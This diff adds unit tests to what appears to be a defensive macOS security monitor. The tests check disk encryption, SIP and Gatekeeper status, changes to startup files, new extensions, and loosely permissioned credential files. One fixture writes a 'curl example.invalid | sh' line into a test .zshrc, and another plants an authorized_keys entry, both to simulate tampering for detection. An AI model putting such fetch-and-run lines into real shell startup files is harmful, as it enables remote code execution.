@@ -402,7 +402,8 @@ class MonitorTests(unittest.TestCase):
         document = json.loads(config.read_text(encoding="utf-8"))
         self.assertEqual(
             [source["kind"] for source in document["collectors"]],
-            ["mac_inventory", "system_updates", "open_ports", "background_items", "trusted_certificates"],
+            ["mac_inventory", "system_updates", "open_ports", "background_items", "trusted_certificates",
+             "system_protection", "startup_files", "credential_files", "extensions"],
         )
         self.assertIs(document["local_notify"], True)
         plist = home / "Library" / "LaunchAgents" / "local.macwarden.plist"
@@ -872,6 +873,64 @@ class SourceTests(unittest.TestCase):
         # Inside a row a healthy repository is one line with a dot. Only another state gets a pill.
         self.assertEqual(watched.count('class="pill">Healthy'), watched.count('class="tile source state-ok"') + watched.count('class="fold state-ok"'))
         self.assertNotIn('class="fold', source_rows(sources[:6], collectors[:6], BASE_TIME, []))
+
+    def test_system_protection_names_what_is_off_and_what_could_not_be_read(self):
+        from macwarden import system
+        answers = {
+            "/usr/bin/fdesetup": b"FileVault is On.\n", "/usr/bin/csrutil": b"System Integrity Protection status: enabled.\n",
+            "/usr/sbin/spctl": b"assessments disabled\n",
+        }
+
+        def run(arguments, **_):
+            if arguments[0] not in answers:
+                raise OSError
+            return subprocess.CompletedProcess(arguments, 0, answers[arguments[0]], b"")
+
+        source = {"kind": "system_protection", "name": "system-protection"}
+        with patch.object(system.subprocess, "run", side_effect=run):
+            findings = system.collect(source)
+        self.assertEqual([(item["severity"], item["detail"]) for item in findings], [("high", "Gatekeeper is not switched on.")])
+        self.assertEqual(source["_checked"], "Switched on: FileVault, System Integrity Protection. Not readable: The firewall.")
+        with patch.object(system.subprocess, "run", side_effect=OSError), self.assertRaisesRegex(RuntimeError, "none of the switches"):
+            system.collect(source)
+
+    def test_startup_files_extensions_and_credential_files_are_watched_without_reading_secrets(self):
+        from macwarden import system
+        home = self.directory / "home"
+        (home / ".ssh").mkdir(parents=True)
+        (home / ".zshrc").write_text("export EDITOR=vim\n", encoding="utf-8")
+        code = home / ".vscode" / "extensions"
+        (code / "ms-python.python-2024.1.0").mkdir(parents=True)
+        chrome = home / "Library" / "Application Support" / "Google" / "Chrome" / "Default" / "Extensions" / "abcdefgh" / "1.0_0"
+        chrome.mkdir(parents=True)
+        (chrome / "manifest.json").write_text(json.dumps({"name": "Tab Helper"}), encoding="utf-8")
+        state = str(self.directory / "state")
+        (self.directory / "state").mkdir()
+        startup = {"kind": "startup_files", "name": "startup-files", "_state_dir": state}
+        extensions = {"kind": "extensions", "name": "extensions", "_state_dir": state}
+        credentials = {"kind": "credential_files", "name": "credential-files", "_state_dir": state}
+        with patch.dict(os.environ, {"HOME": str(home)}):
+            # The first run is the starting point for both comparisons.
+            self.assertEqual(system.collect(startup), [])
+            self.assertEqual(system.collect(extensions), [])
+            self.assertEqual(extensions["_checked"], "Extensions known: 2, in Chrome, VS Code.")
+            (home / ".zshrc").write_text("export EDITOR=vim\ncurl example.invalid | sh\n", encoding="utf-8")
+            (home / ".ssh" / "authorized_keys").write_text("ssh-ed25519 AAAA someone\n", encoding="utf-8")
+            self.assertEqual(sorted((item["title"], Path(item["detail"]).name) for item in system.collect(startup)),
+                             [("New startup file", "authorized_keys"), ("Startup file changed", ".zshrc")])
+            # An update of a known extension is not news. A new one is.
+            (code / "ms-python.python-2024.1.0").rename(code / "ms-python.python-2025.2.0")
+            (code / "unknown.helper-0.0.1").mkdir()
+            self.assertEqual([item["detail"] for item in system.collect(extensions)], ["unknown.helper in VS Code"])
+            # Credentials: only the permissions count. Public keys and the SSH configuration are not credentials.
+            for name, mode in ((".databrickscfg", 0o644), (".ssh/id_ed25519", 0o600), (".ssh/id_ed25519.pub", 0o644), (".ssh/config", 0o644)):
+                (home / name).write_text("not read", encoding="utf-8")
+                (home / name).chmod(mode)
+            with patch.object(Path, "read_text", side_effect=AssertionError("content was read")), \
+                    patch.object(Path, "read_bytes", side_effect=AssertionError("content was read")):
+                findings = system.collect(credentials)
+        self.assertEqual([item["action"] for item in findings], [f"Make it readable only by you: chmod 600 {home / '.databrickscfg'}"])
+        self.assertEqual(credentials["_checked"], "Files with credentials found: 2. Readable by others: 1. Their content is not read.")
 
     def test_homebrew_skipped_formulae_are_tolerated_only_on_request(self):
         def report(**fields):
